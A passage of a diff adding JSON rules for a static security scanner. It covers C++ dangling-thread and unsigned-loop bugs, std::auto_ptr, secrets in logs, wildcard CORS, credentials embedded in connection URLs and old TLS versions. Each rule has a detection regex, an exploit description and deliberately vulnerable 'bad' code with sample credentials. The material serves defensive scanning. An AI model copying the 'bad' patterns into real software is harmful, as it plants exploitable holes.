+  "title": "Detached thread uses local variables",
+  "severity": "high",
+  "cwe": 416,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bstd::thread\\b[^;[\\]]{0,80}\\[\\s*&[^\\]]*\\][^]{0,600}?\\.\\s*detach\\s*\\(",
+   "flags": ""
+  },
+  "why": "the function can end first, and the thread then uses variables that are gone.",
+  "fix": "Copy what it needs ([x] or [=]), or use std::jthread, which waits.",
+  "exploit": "The thread writes into a stack that belongs to other functions by then.",
+  "bad": "void f() {\n  int n = 1;\n  std::thread t([&] { use(n); });\n  t.detach();\n}",
+  "good": "void f() {\n  int n = 1;\n  std::jthread t([n] { use(n); });\n}",
+  "more": []
+ },
+ {
+  "id": "CPP012",
+  "title": "Loop that never ends",
+  "severity": "medium",
+  "cwe": 835,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bfor\\s*\\(\\s*(?:(?:std::)?size_t|unsigned(?:\\s+(?:int|long|char))?|uint\\d+_t)\\s+(\\w+)\\s*=[^;]*;\\s*\\1\\s*>=\\s*0\\s*;",
+   "flags": ""
+  },
+  "why": "an unsigned number is never below 0. After 0 comes the largest one, far behind the end.",
+  "fix": "Use for (size_t i = n; i-- > 0;), or a signed type.",
+  "exploit": "The loop reads or writes far outside of the array, which ends the program or changes other data.",
+  "bad": "void f(int *a, size_t n) {\n  for (size_t i = n - 1; i >= 0; i--) a[i] = 0;\n}",
+  "good": "void f(int *a, size_t n) {\n  for (size_t i = n; i-- > 0;) a[i] = 0;\n}",
+  "more": []
+ },
+ {
+  "id": "CPP013",
+  "title": "std::auto_ptr is unsafe",
+  "severity": "low",
+  "cwe": 477,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bstd::auto_ptr\\s*<",
+   "flags": ""
+  },
+  "why": "copying it empties the original without a word. C++17 has removed it.",
+  "fix": "Use std::unique_ptr with std::move().",
+  "exploit": "After an innocent looking copy, the program follows an empty pointer and ends.",
+  "bad": "void f() { std::auto_ptr<Item> p(new Item()); }",
+  "good": "void f() { auto p = std::make_unique<Item>(); }",
+  "more": []
+ },
+ {
+  "id": "GEN008",
+  "title": "Secret written to the log",
+  "severity": "medium",
+  "cwe": 532,
+  "langs": [
+   "php",
+   "javascript",
+   "python"
+  ],
+  "pattern": {
+   "source": "\\b(?:console\\.(?:log|info|debug|error|warn)|print|error_log|(?:logger|logging|log)\\.\\w+)\\s*\\([^()\\n;]*(?<![\\w])\\$?(?:\\w+(?:\\.|->))?\\w*(?:passw(?:or)?d|secret|api_?key|private_?key|access_?token)\\s*[,)}]",
+   "flags": "i"
+  },
+  "why": "logs are kept for long, copied to other systems, and read by many people.",
+  "fix": "Leave it out, or log only whether it was there.",
+  "exploit": "Whoever can read the log, or an old copy of it, can sign in with what it holds.",
+  "bad": "console.log('signing in', user, password);",
+  "good": "console.log('signing in', user);",
+  "more": [
+   {
+    "bad": "print('login', user.password)",
+    "good": "print('login', user.name)"
+   },
+   {
+    "bad": "<?php\nerror_log('key: ' . $api_key);",
+    "good": "<?php\nerror_log('key is set');"
+   }
+  ]
+ },
+ {
+  "id": "GEN009",
+  "title": "Every website may read the answers",
+  "severity": "medium",
+  "cwe": 942,
+  "langs": [
+   "php",
+   "javascript",
+   "python"
+  ],
+  "pattern": {
+   "source": "\\bAccess-Control-Allow-Origin[\"']?\\]?\\s*[:,=]\\s*[\"']?\\*",
+   "flags": "i"
+  },
+  "view": "text",
+  "why": "pages of others can call this from the browser of a visitor and read what comes back.",
+  "fix": "Name the websites that need it.",
+  "exploit": "A page of the attacker asks a service in the network of the victim, and sends the answers on.",
+  "bad": "<?php\nheader('Access-Control-Allow-Origin: *');",
+  "good": "<?php\nheader('Access-Control-Allow-Origin: https://app.example.com');",
+  "more": [
+   {
+    "bad": "res.setHeader('Access-Control-Allow-Origin', '*');",
+    "good": "res.setHeader('Access-Control-Allow-Origin', 'https://app.example.com');"
+   }
+  ]
+ },
+ {
+  "id": "GEN010",
+  "title": "Password in an address",
+  "severity": "high",
+  "cwe": 798,
+  "langs": [
+   "php",
+   "javascript",
+   "python",
+   "c",
+   "config"
+  ],
+  "pattern": {
+   "source": "\\b(?:mysql|mariadb|postgres(?:ql)?|mongodb(?:\\+srv)?|redis|amqps?|s?ftp|https?):\\/\\/[^\\s:@/\"'{}$<>]{1,60}:[^\\s:@/\"'{}$<>]{4,100}@[\\w.-]+",
+   "flags": "i"
+  },
+  "view": "text",
+  "redact": true,
+  "why": "anyone who can read the code can read this password, and it stays in the Git history.",
+  "fix": "Load the address from an environment variable, and replace the password.",
+  "exploit": "Programs search public code for such addresses all the time, and try them within minutes.",
+  "bad": "<?php\n$db = connect('postgres://shop:Tr0ub4dor3@db.internal/shop');",
+  "good": "<?php\n$db = connect(getenv('DATABASE_URL'));",
+  "more": [
+   {
+    "bad": "const db = connect('mongodb+srv://shop:h7Kd92mQ@cluster0.mongodb.net/shop');",
+    "good": "const db = connect(process.env.DATABASE_URL);"
+   }
+  ],
+  "when": {
+   "lacks": [
+    {
+     "where": -1,
+     "source": ":(?:pass(?:word|wd)?|user|secret|x{3,}|\\*+|example|changeme|test)@|@(?:localhost|127\\.0\\.0\\.1|(?:\\w+\\.)?example\\.)",
+     "flags": "i"
+    }
+   ]
+  }
+ },
+ {
+  "id": "GEN011",
+  "title": "Outdated TLS version",
+  "severity": "medium",
+  "cwe": 326,
+  "langs": [
+   "php",
+   "javascript",
+   "python",
+   "c"
+  ],
+  "pattern": {
+   "source": "(?<![-!\\w])(?:PROTOCOL_)?(?:SSLv[23]|TLSv1(?:[._]1)?)(?:_(?:client_|server_)?method)?(?![\\w.])",
+   "flags": ""
+  },
+  "view": "text",
+  "why": "SSL and the first versions of TLS have known holes.",
+  "fix": "Ask for TLS 1.2 at least, or leave the choice to the library.",
+  "exploit": "Someone on the network path uses the holes of the old version (POODLE, BEAST) to read parts of the traffic.",
+  "bad": "tls.connect({ host, minVersion: 'TLSv1' });",
+  "good": "tls.connect({ host, minVersion: 'TLSv1.2' });",
+  "more": [
+   {
+    "bad": "ctx = ssl.SSLContext(ssl.PROTOCOL_TLSv1)",
+    "good": "ctx = ssl.create_default_context()"
+   }
+  ]
+ }
+]
